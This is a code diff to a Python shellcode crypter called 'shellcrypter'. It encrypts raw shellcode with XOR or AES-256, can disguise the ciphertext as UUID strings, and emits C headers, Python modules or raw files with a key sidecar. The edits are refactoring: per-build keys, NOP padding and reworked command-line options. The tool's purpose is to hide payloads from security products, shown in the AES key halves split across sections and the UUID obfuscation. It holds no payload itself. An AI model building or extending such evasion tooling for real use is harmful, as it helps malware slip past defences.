@@ -92,74 +92,6 @@ def validate_output_path(path_str: str | Path) -> Path:
     return path
 
 
-# ------------------------------------------------------- CLI key parsing (verbatim)
-
-def parse_xor_key(raw_key: str) -> bytes:
-    """Encodes a string XOR key as UTF-8 bytes.
-
-    Args:
-        raw_key (str): The UTF-8 string key.
-
-    Returns:
-        bytes: The encoded string as bytes.
-
-    Raises:
-        argparse.ArgumentTypeError: If the length of the key is not at least 1 byte.
-    """
-    if not raw_key:
-        raise argparse.ArgumentTypeError("Key must be at least 1 byte")
-    return raw_key.encode("utf-8")
-
-
-def parse_xor_key_hex(raw_key: str) -> bytes:
-    """Parses a hexadecimal XOR key into bytes.
-
-    Accepts an optional ``0x`` prefix and spaces between hexadecimal bytes.
-
-    Args:
-        raw_key (str): The hexadecimal string key.
-
-    Returns:
-        bytes: The encoded hexadecimal string key as bytes.
-
-    Raises:
-        argparse.ArgumentTypeError: If the length of the key is not at least 1 byte
-            or the string is not valid hexadecimal.
-    """
-    if not raw_key:
-        raise argparse.ArgumentTypeError("Hex key must be at least 1 byte")
-
-    # Allow spaces between hex bytes, e.g.:
-    #   0xdeadbeef
-    #   0xDE AD BE EF
-    #   deadbeef
-    #   DE AD BE EF
-    hex_part = raw_key
-
-    if hex_part.lower().startswith("0x"):
-        hex_part = hex_part[2:]
-
-    if not hex_part or not re.fullmatch(r"[0-9a-fA-F ]+", hex_part):
-        raise argparse.ArgumentTypeError(
-            f"Invalid hex key '{raw_key}': contains non-hex characters "
-            "or invalid whitespace"
-        )
-
-    cleaned_key = hex_part.replace(" ", "")
-
-    try:
-        key_bytes = bytes.fromhex(cleaned_key)
-    except ValueError as err:
-        raise argparse.ArgumentTypeError(
-            f"Invalid hex key '{raw_key}': must contain valid even-length hex digits"
-        ) from err
-
-    if not key_bytes:
-        raise argparse.ArgumentTypeError("Hex key must be at least 1 byte")
-
-    return key_bytes
-
-
 # ------------------------------------------------------------------ algorithms
 
 def xor_encrypt(data: bytes, key: bytes) -> bytes:
@@ -272,17 +204,18 @@ def unpack_uuid(uuid: str) -> bytes:
 
 
 def _pack_uuid_blocks(ciphertext: bytes) -> tuple[list[str], int]:
-    """Zero-pads ciphertext to a 16-byte multiple and packs it as UUID strings.
+    """NOP-pads ciphertext to a 16-byte multiple and packs it as UUID strings.
 
-    The zero padding is emission-only: callers keep the exact ciphertext and
-    its length alongside the UUID list.
+    The padding uses 0x90 (NOP) — not zeros, which would be the destructive
+    `add [rax], al` if ever executed. Padding is emission-only: callers keep
+    the exact ciphertext and its length alongside the UUID list.
 
     Returns:
         (uuids, uuid_count) with uuid_count == ceil(len(ciphertext) / 16).
     """
     padded = ciphertext
     if len(padded) % 16:
-        padded += b"\x00" * (16 - len(padded) % 16)
+        padded += b"\x90" * (16 - len(padded) % 16)
     uuids = [pack_uuid(padded[j:j + 16]) for j in range(0, len(padded), 16)]
     return uuids, len(uuids)
 
@@ -324,29 +257,31 @@ def assemble_source(source: str) -> bytes:
         return (tmpdir / "sc_prologue.bin").read_bytes()
 
 
-def load_prologue(prologue: str | Path | None) -> bytes:
-    """Loads prologue bytes from str (.S source text), Path, or None.
+def load_prologue(prologue: Path | None) -> bytes:
+    """Loads prologue bytes from Path or None.
 
     Content-based heuristic for Path inputs: a file containing a NUL byte or
     failing UTF-8 decode is an assembled binary stub and is used as-is;
     anything else is .S text and is assembled.
 
     Args:
-        prologue: None (empty stub), str (.S source text), or Path (.S text
-            file or assembled .bin stub).
+        prologue: None (empty stub), or Path to a .S text file or assembled
+            .bin stub.
 
     Returns:
         bytes: The prologue stub bytes; b"" for None.
 
     Raises:
-        ValueError: If the stub is empty, the file is unreadable/empty, or the
-            assembly fails.
+        ValueError: If the stub is empty, the file is unreadable/empty, the
+            assembly fails, or prologue is a str.
     """
     if prologue is None:
         return b""
     if isinstance(prologue, str):
-        data = assemble_source(prologue)
-    elif isinstance(prologue, Path):
+        raise ValueError(
+            "prologue must be None or a Path (.S text file or assembled .bin); "
+            "got str")
+    if isinstance(prologue, Path):
         try:
             raw = prologue.read_bytes()
         except OSError as exc:
@@ -364,7 +299,7 @@ def load_prologue(prologue: str | Path | None) -> bytes:
                 data = assemble_source(text)
     else:
         raise ValueError(
-            "prologue must be None, str (.S source), or Path; "
+            "prologue must be None or a Path (.S text file or assembled .bin); "
             f"got {type(prologue).__name__}")
     if not data:
         raise ValueError("Assembled prologue stub is empty")
@@ -392,8 +327,8 @@ class PayloadResult:
     obfuscate: str | None
     prologue: bytes
     plaintext: bytes          # prologue + shellcode (exact, pre-encryption)
-    ciphertext: bytes         # exact, pre-zero-padding
-    key: bytes                # full key (aes256); b"" for xor
+    ciphertext: bytes         # exact, pre-padding
+    key: bytes                # full key for both algorithms (aes256; xor per-build)
     key_text: bytes           # aes256 first half; b"" for xor
     key_rdata: bytes          # aes256 second half, pre-masked k2 ^ k1; b"" for xor
     sc_key: bytes             # xor key (same object as key); b"" for aes256
@@ -407,7 +342,7 @@ class PayloadResult:
 
 
 def build_payload(shellcode: Path, algorithm: str, key: bytes | None = None,
-                  prologue: str | Path | None = None,
+                  prologue: Path | None = None,
                   obfuscate: str | None = None) -> PayloadResult:
     """Encrypts (and optionally obfuscates) one shellcode payload.
 
@@ -417,9 +352,10 @@ def build_payload(shellcode: Path, algorithm: str, key: bytes | None = None,
     Args:
         shellcode: Path to the raw shellcode file (must exist, be a file, be non-empty).
         algorithm: One of ALGORITHMS; no default — always explicit.
-        key: xor — REQUIRED, non-empty. aes256 — None mints a per-build 32-byte
-            key; a supplied key must be exactly 32 bytes.
-        prologue: None, .S source text (str), or Path to .S text / assembled .bin.
+        key: Both algorithms — None mints a per-build key via generate_key(32).
+            A supplied xor key must be non-empty; a supplied aes256 key must be
+            exactly 32 bytes.
+        prologue: None or Path to a .S text / assembled .bin file.
         obfuscate: None or one of OBFUSCATIONS.
 
     Returns:
@@ -439,8 +375,10 @@ def build_payload(shellcode: Path, algorithm: str, key: bytes | None = None,
     plaintext = prologue_bytes + shellcode_bytes
 
     if algorithm == "xor":
-        if key is None or len(key) == 0:
-            raise ValueError("Algorithm 'xor' requires a non-empty key")
+        if key is None:
+            key = generate_key(32)
+        elif len(key) == 0:
+            raise ValueError("Supplied xor key must be non-empty")
         ciphertext = _ENCRYPT_DISPATCH[algorithm](plaintext, key, b"")
         key_text = key_rdata = iv = b""
         sc_key = key
@@ -479,7 +417,7 @@ def build_payload(shellcode: Path, algorithm: str, key: bytes | None = None,
 
 # -------------------------------------------------------------------- emitters
 
-def format_c_array(name: str, data: bytes | bytearray, decl: str = "unsigned char",
+def _format_c_array(name: str, data: bytes | bytearray, decl: str = "unsigned char",
                    attr: str = "") -> str:
     """Formats a C byte array: 16 hex bytes per line, 0x%02X, comma-separated,
     plus the #define NAME_LEN line. decl = full C type prefix; attr = declarator
@@ -493,12 +431,12 @@ def format_c_array(name: str, data: bytes | bytearray, decl: str = "unsigned cha
     return "\n".join(lines)
 
 
-def _c_comment(result: PayloadResult, generated_by: str) -> list[str]:
+def _c_comment(result: PayloadResult) -> list[str]:
     """Comment block stating algorithm and encoding; aes headers end with the
     completed key-halves NOTE, xor headers close the comment inline."""
     obf = result.obfuscate if result.obfuscate else "none"
     lines = [
-        f"/* Generated by {generated_by}.",
+        "/* Generated by shellcrypter.",
         f"   Build timestamp: {datetime.now(timezone.utc).strftime('%Y-%m-%dT%H:%M:%SZ')}",
         f"   Input: {result.input_name} sha256={result.input_sha256}",
         f"   Algorithm: {ALGORITHM_LABELS[result.algorithm]}",
@@ -513,9 +451,11 @@ def _c_comment(result: PayloadResult, generated_by: str) -> list[str]:
     return lines
 
 
-def emit_c_header(result: PayloadResult, generated_by: str = "shellcrypter") -> str:
-    """Emits the C header for a PayloadResult (all four shapes: aes/xor x uuid/none)."""
-    chunks: list[str] = ["\n".join(_c_comment(result, generated_by)), ""]
+def emit_c_header(result: PayloadResult) -> str:
+    """Emits the C header for a PayloadResult (all four shapes: aes/xor x uuid/none).
+
+    Line 1 is hardcoded: ``/* Generated by shellcrypter.``"""
+    chunks: list[str] = ["\n".join(_c_comment(result)), ""]
 
     if result.obfuscate == "uuid":
         chunks.append(f"#define SC_UUID_COUNT {result.uuid_count}")
@@ -533,16 +473,16 @@ def emit_c_header(result: PayloadResult, generated_by: str = "shellcrypter") -> 
             chunks.append(f"#define SC_PAYLOAD_LEN {len(result.ciphertext)}")
             chunks.append("")
     else:
-        chunks.append(format_c_array("sc_payload", result.ciphertext,
+        chunks.append(_format_c_array("sc_payload", result.ciphertext,
                                      decl="const unsigned char"))
 
     if result.algorithm == "aes256":
-        chunks.append(format_c_array("key_text", result.key_text, decl="const unsigned char",
+        chunks.append(_format_c_array("key_text", result.key_text, decl="const unsigned char",
                                      attr=' __attribute__((section(".text")))'))
-        chunks.append(format_c_array("key_rdata", result.key_rdata, decl="const unsigned char"))
-        chunks.append(format_c_array("sc_iv", result.iv))
+        chunks.append(_format_c_array("key_rdata", result.key_rdata, decl="const unsigned char"))
+        chunks.append(_format_c_array("sc_iv", result.iv))
     else:
-        chunks.append(format_c_array("sc_key", result.sc_key))
+        chunks.append(_format_c_array("sc_key", result.sc_key))
 
     if result.prologue:
         chunks.append(f"#define SC_PROLOGUE_LEN {len(result.prologue)}")
@@ -580,8 +520,37 @@ def emit_python_module(result: PayloadResult) -> str:
 
 
 def emit_raw(result: PayloadResult) -> bytes:
-    """The ciphertext bytes exactly (prologue already inside); no key material."""
+    """The ciphertext bytes exactly (prologue already inside); no key material.
+
+    Key/algorithm metadata rides in the plaintext ``.meta`` sidecar written by
+    ``emit_payload`` (see ``_emit_raw_meta``).
+    """
     return result.ciphertext
+
+
+def _emit_raw_meta(result: PayloadResult) -> str:
+    """Plaintext sidecar for raw mode: key/algorithm metadata as C + Python
+    literals (aes256 carries the FULL key, not the halves)."""
+    key_lit = "".join(f"\\x{byte:02x}" for byte in result.key)
+    lines = [
+        "# Generated by shellcrypter.",
+        f"# Build timestamp: {datetime.now(timezone.utc).strftime('%Y-%m-%d %H:%M:%S UTC')}",
+        f"# Input: {result.input_name} sha256={result.input_sha256}",
+        f"# Algorithm: {ALGORITHM_LABELS[result.algorithm]}",
+        "# Encryption key:",
+        f'# C: const char* key = "{key_lit}";',
+        f'# Python: bytearray(b"{key_lit}")',
+    ]
+    if result.algorithm == "aes256":
+        iv_lit = "".join(f"\\x{byte:02x}" for byte in result.iv)
+        lines += [
+            "# Encryption IV:",
+            f'# C: const char* iv = "{iv_lit}";',
+            f'# Python: bytearray(b"{iv_lit}")',
+        ]
+    if result.prologue:
+        lines.append(f"# SC_PROLOGUE_LEN: {len(result.prologue)}")
+    return "\n".join(lines) + "\n"
 
 
 # ------------------------------------------------------------------ verify
@@ -664,14 +633,15 @@ def verify_header(header_text: str, result: PayloadResult) -> None:
 # --------------------------------------------------------------- orchestration
 
 def emit_payload(shellcode: Path, mode: str, out_path: Path, algorithm: str,
-                 key: bytes | None = None, prologue: str | Path | None = None,
-                 obfuscate: str | None = None,
-                 generated_by: str = "shellcrypter") -> PayloadResult:
+                 key: bytes | None = None, prologue: Path | None = None,
+                 obfuscate: str | None = None) -> PayloadResult:
     """One-call pipeline: build -> emit -> (C mode) verify -> atomic write.
 
     C mode goes through a temp file and parse-based verification; on verify
-    failure the temp file is unlinked and nothing is written. Python/raw modes
-    are written directly. The module is silent — callers own logging.
+    failure the temp file is unlinked and nothing is written. Python mode is
+    written directly. Raw mode writes the ciphertext to ``out_path`` and a
+    plaintext ``.meta`` sidecar (key/algorithm metadata) next to it. The
+    module is silent — callers own logging.
 
     Args:
         shellcode: Path to the raw shellcode file.
@@ -679,9 +649,8 @@ def emit_payload(shellcode: Path, mode: str, out_path: Path, algorithm: str,
         out_path: Destination file path (must differ from the shellcode path).
         algorithm: One of ALGORITHMS.
         key: See build_payload.
-        prologue: See build_payload.
+        prologue: See build_payload (Path or None).
         obfuscate: One of OBFUSCATIONS; C mode only.
-        generated_by: Provenance string for the C header comment line 1.
 
     Returns:
         PayloadResult: The full build result.
@@ -703,7 +672,7 @@ def emit_payload(shellcode: Path, mode: str, out_path: Path, algorithm: str,
                            obfuscate=obfuscate)
 
     if mode == "c":
-        header_text = emit_c_header(result, generated_by=generated_by)
+        header_text = emit_c_header(result)
         tmp = out_path.with_name(out_path.name + ".tmp")
         tmp.write_text(header_text)
         try:
@@ -716,6 +685,7 @@ def emit_payload(shellcode: Path, mode: str, out_path: Path, algorithm: str,
         out_path.write_text(emit_python_module(result))
     else:
         out_path.write_bytes(emit_raw(result))
+        out_path.with_name(out_path.name + ".meta").write_text(_emit_raw_meta(result))
     return result
 
 
@@ -749,25 +719,6 @@ def setup_argparse() -> argparse.Namespace:
         )
     )
 
-    # --key and --key-hex can not be used together
-    key_group = parser.add_mutually_exclusive_group()
-
-    key_group.add_argument(
-        "-k",
-        "--key",
-        type=parse_xor_key,
-        metavar="KEY",
-        help="XOR key as a UTF-8 string (e.g 'sup3rSecret'); xor only",
-    )
-
-    key_group.add_argument(
-        "-x",
-        "--key-hex",
-        type=parse_xor_key_hex,
-        metavar="HEX_KEY",
-        help="XOR key as hexadecimal bytes (e.g '0xdeadbeef', '0xDE AD BE EF', 'deadbeef', 'DE AD BE EF'); xor only",
-    )
-
     parser.add_argument(
         "-i",
         "--input",
@@ -775,6 +726,16 @@ def setup_argparse() -> argparse.Namespace:
         required=True,
         metavar="FILE",
         help="Input file path containing raw shellcode",
+    )
+
+    parser.add_argument(
+        "-p",
+        "--prologue",
+        type=Path,
+        default=None,
+        metavar="FILE",
+        help="Optional prologue: .S assembly text is assembled, a binary file "
+             "is used as-is; prepended before encryption",
     )
 
     parser.add_argument(
@@ -799,7 +760,7 @@ def setup_argparse() -> argparse.Namespace:
         "--algorithm",
         choices=list(ALGORITHMS),
         default="xor",
-        help="Encryption algorithm (default xor; aes256 generates a per-build key)",
+        help="Encryption algorithm (default xor; keys are generated per build)",
     )
 
     parser.add_argument(
@@ -810,27 +771,11 @@ def setup_argparse() -> argparse.Namespace:
         help="Ciphertext obfuscation (default none; only valid with --mode c)",
     )
 
-    parser.add_argument(
-        "--prologue",
-        type=Path,
-        default=None,
-        metavar="FILE",
-        help="Optional prologue: .S assembly text is assembled, a binary file "
-             "is used as-is; prepended before encryption",
-    )
-
     args = parser.parse_args()
 
     # Prevent accidentally truncating the input file by using it as output.
     if args.input.resolve() == Path(args.output).resolve():
         parser.error("Input and output paths cannot be the same file.")
-
-    if args.algorithm == "xor" and args.key is None and args.key_hex is None:
-        parser.error("--key or --key-hex is required when --algorithm xor")
-
-    if args.algorithm == "aes256" and (args.key is not None or args.key_hex is not None):
-        parser.error("--key/--key-hex apply to --algorithm xor only "
-                     "(aes256 keys are generated per build)")
 
     return args
 
@@ -839,29 +784,18 @@ def main():
     """Reads the input shellcode and emits the encrypted payload in the selected mode."""
     args = setup_argparse()
 
-    key = args.key if args.key is not None else args.key_hex
-
     try:
         result = emit_payload(
             args.input,
             mode=args.mode,
             out_path=args.output,
             algorithm=args.algorithm,
-            key=key,
             prologue=args.prologue,
             obfuscate=args.obfuscate,
         )
     except ValueError as exc:
         print(f"[!] {exc}", file=sys.stderr)
         raise SystemExit(1)
-
-    if args.algorithm == "aes256" and args.mode == "raw":
-        # Raw mode ships no key material — stderr is the only copy of the key.
-        print(f"key_text : {result.key_text.hex()}", file=sys.stderr)
-        print(f"key_rdata: {result.key_rdata.hex()}", file=sys.stderr)
-        print(f"sc_iv    : {result.iv.hex()}", file=sys.stderr)
-        if result.prologue:
-            print(f"SC_PROLOGUE_LEN: {len(result.prologue)}", file=sys.stderr)
 
 
 __all__ = [
